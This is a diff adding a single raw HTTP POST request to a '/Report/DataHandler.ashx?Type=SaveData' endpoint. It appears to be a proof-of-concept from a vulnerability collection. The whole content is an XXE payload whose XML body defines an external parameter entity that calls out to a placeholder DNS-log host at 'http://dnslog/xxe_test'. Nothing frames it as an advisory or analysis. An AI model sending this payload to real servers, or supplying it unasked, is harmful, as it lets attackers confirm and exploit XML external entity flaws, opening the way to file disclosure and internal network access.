@@ -1,0 +1,9 @@
+POST /Report/DataHandler.ashx?Type=SaveData HTTP/1.1
+Host: 
+Content-Type: application/xml
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+<!ENTITY % remote SYSTEM "http://dnslog/xxe_test">
+%remote;]>
+<root/>
